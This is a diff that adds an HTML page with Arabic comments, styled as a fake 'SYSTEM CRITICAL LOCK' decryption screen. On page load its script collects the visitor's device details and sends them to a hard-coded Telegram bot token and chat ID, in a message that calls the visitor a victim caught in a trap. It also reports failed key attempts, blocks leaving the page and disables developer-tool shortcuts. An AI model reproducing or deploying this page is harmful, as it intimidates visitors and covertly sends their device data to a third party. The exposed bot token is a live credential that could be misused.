@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>SYSTEM BREACHED - s_a_3.1.3</title>
+    <style>
+        body { 
+            /* خلفية هكر متحركة من الإنترنت */
+            background: url('https://i.giphy.com/media/v1.Y2lkPTc5MGI3NjExNHJueGZ3bmZ3bmZ3bmZ3bmZ3bmZ3bmZ3bmZ3bmZ3bmZ3JmVwPXYxX2ludGVybmFsX2dpZl9ieV9pZCZjdD1n/YmZOBDY36S7uM/giphy.gif') no-repeat center center fixed; 
+            background-size: cover;
+            color: #0f0; 
+            font-family: 'Courier New', monospace; 
+            margin: 0; 
+            overflow: hidden; 
+            height: 100vh; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            user-select: none; 
+        }
+        
+        /* طبقة سوداء شفافة فوق الخلفية لزيادة وضوح النص */
+        .overlay {
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.7);
+            z-index: 1;
+        }
+
+        .lock-container { 
+            position: relative;
+            z-index: 10;
+            background: rgba(0, 20, 0, 0.9); 
+            border: 2px solid #0f0; 
+            padding: 40px; 
+            text-align: center; 
+            box-shadow: 0 0 50px #0f0; 
+            border-radius: 10px; 
+            width: 450px; 
+        }
+
+        h1 { color: #ff0000; text-shadow: 0 0 10px red; margin: 0; font-size: 32px; font-weight: bold; }
+        .timer-display { font-size: 70px; color: #fff; margin: 20px 0; display: none; }
+        input { background: #000; border: 1px solid #0f0; color: #0f0; padding: 12px; font-size: 20px; width: 85%; text-align: center; margin: 25px 0; outline: none; }
+        button { background: #0f0; color: #000; border: none; padding: 12px 40px; font-size: 18px; font-weight: bold; cursor: pointer; transition: 0.5s; }
+        button:hover { background: #fff; color: #000; box-shadow: 0 0 20px #fff; }
+        .loading-text { font-size: 14px; color: #888; margin-top: 20px; font-style: italic; }
+    </style>
+</head>
+<body oncontextmenu="return false;">
+    <div class="overlay"></div>
+
+    <div class="lock-container">
+        <h1>[ SYSTEM CRITICAL LOCK ]</h1>
+        <p id="msg">بروتوكول الحماية نشط.. أدخل مفتاح فك التشفير</p>
+        
+        <div id="countdown" class="timer-display">3</div>
+
+        <div id="input-area">
+            <input type="password" id="key-input" placeholder="ACCESS KEY">
+            <br>
+            <button onclick="check()">DECRYPT SYSTEM</button>
+        </div>
+        
+        <div class="loading-text" id="status">جاري مراقبة الجلسة...</div>
+    </div>
+
+    <script>
+        const myKey = "x_g_r313_lock";
+        const botToken = "7660425854:AAGxXLpTKDVzWxHmCO2ge7XoLXYBQRpF2PY";
+        const chatId = "7668656550";
+
+        // 1. سحب معلومات الجهاز فور الدخول
+        async function sendDeviceInfo() {
+            let batt = "غير متاح";
+            try {
+                const b = await navigator.getBattery();
+                batt = `${(b.level * 100).toFixed(0)}% (${b.charging ? 'يشحن' : 'لا يشحن'})`;
+            } catch(e) {}
+
+            const data = `
+🚀 تم دخول ضحية جديدة للفخ 🚀
+👤 المبرمج: s_a_3.1.3
+-------------------------
+📱 النظام: ${navigator.platform}
+🧠 المعالج: ${navigator.hardwareConcurrency} أنوية
+💾 الرام: ${navigator.deviceMemory || 'غير معروف'} GB
+🔋 البطارية: ${batt}
+🖥️ الشاشة: ${window.screen.width}x${window.screen.height}
+🌍 اللغة: ${navigator.language}
+⏰ الوقت: ${new Date().toLocaleString('ar-EG')}
+            `;
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(data)}`);
+        }
+
+        window.onload = sendDeviceInfo;
+
+        // 2. منع الخروج من الصفحة
+        window.onbeforeunload = function() {
+            return "تحذير: لا يمكنك مغادرة هذه الصفحة!";
+        };
+
+        // 3. التحقق والعد التنازلي
+        function check() {
+            const input = document.getElementById('key-input').value;
+            if (input === myKey) {
+                document.getElementById('input-area').style.display = 'none';
+                document.getElementById('msg').innerText = "تم قبول المفتاح. جاري فك القيود...";
+                const timer = document.getElementById('countdown');
+                timer.style.display = 'block';
+                
+                let s = 3;
+                const i = setInterval(() => {
+                    s--;
+                    timer.innerText = s;
+                    if (s === 0) {
+                        clearInterval(i);
+                        window.onbeforeunload = null; 
+                        window.location.href = "https://www.google.com";
+                    }
+                }, 1000);
+            } else {
+                document.getElementById('status').innerText = "خطأ: محاولة فك تشفير غير مصرح بها!";
+                document.getElementById('key-input').value = "";
+                fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent("⚠️ محاولة فاشلة بكلمة سر خاطئة من الضحية!")}`);
+            }
+        }
+
+        // تعطيل الاختصارات (F12, etc)
+        document.onkeydown = (e) => {
+            if (e.keyCode == 123 || (e.ctrlKey && e.shiftKey && (e.keyCode == 73 || e.keyCode == 74)) || (e.ctrlKey && e.keyCode == 85)) return false;
+        };
+    </script>
+</body>
+</html>
